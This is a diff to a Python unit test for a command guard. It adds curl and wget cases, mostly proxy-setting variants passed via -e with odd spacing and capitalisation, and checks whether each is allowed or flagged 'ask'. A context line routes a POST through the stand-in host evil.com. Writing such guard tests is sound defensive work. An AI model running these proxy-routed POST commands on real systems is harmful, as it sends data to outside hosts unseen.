@@ -137,6 +137,10 @@ class GuardTest(unittest.TestCase):
             ("curl -d a -xevil.com localhost", self.feature, "ask"),
             ("curl -sSo o.json -d a localhost", self.feature, "allow"),
             ("curl -sx proxyhost:8080 -d a localhost", self.feature, "ask"),
+            ("curl --proxy-anyauth --noproxy '*' -d a localhost", self.feature, "allow"),
+            ("wget -ehttp_proxy=h --post-data=a localhost", self.feature, "ask"),
+            ("wget -qe http_proxy=h --post-data=a localhost", self.feature, "ask"),
+            ("wget --post-data=a -e 'Http_Proxy=h' localhost", self.feature, "ask"),
             ("curl -d a 'localhost/api?proxy=1' -H 'X: proxy=1'", self.feature, "allow"),
             ("wget -qO o.json --post-data a localhost", self.feature, "allow"),
         ])
